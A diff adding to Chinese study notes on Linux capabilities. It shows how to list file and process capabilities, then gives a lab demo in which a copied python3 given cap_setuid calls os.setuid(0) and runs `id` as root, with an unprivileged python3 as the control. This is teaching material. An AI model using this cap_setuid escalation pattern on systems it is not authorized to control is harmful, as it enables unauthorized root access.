@@ -32,8 +32,28 @@ which getcap setcap capsh getpcaps
 ```bash
 sudo getcap -r / 2>/dev/null
 ```
-
+![](file-20261206211926519.png)
+这里说明找到了`/usr/bin/fping`这个程序有 使用 RAW/PACKET 套接字这个能力。这是root才有的
 2. **查看当前进程的 Capabilities**
 ```bash
 getpcaps $$
 ```
+![](file-20261206212019434.png)
+这里表示当前shell没有**Capabilities**
+
+# 利用演示
+```bash
+cp "$(command -v python3)" /tmp/python3-cap-lab # 复制一份python解释器做演示
+
+sudo setcap cap_setuid+ep /tmp/python3-cap-lab # 给python解释器赋予cap_setuid这个Capabilities
+
+/tmp/python3-cap-lab -c 'import os; os.setuid(0); print("uid =", os.getuid()); os.system("id")'
+# 用python解释器直接给自己setuid为0，也就是root。并且执行id命令
+
+python3 -c 'import os; os.setuid(0); print("uid =", os.getuid()); os.system("id")'
+# 用原来的python（也就是没有Capabilities的python）做对照
+
+```
+![](file-20261206212501761.png)
+看到有**Capabilities**的python通过setuid能力直接获得了root权限
+原本的python同样的操作却报权限不够
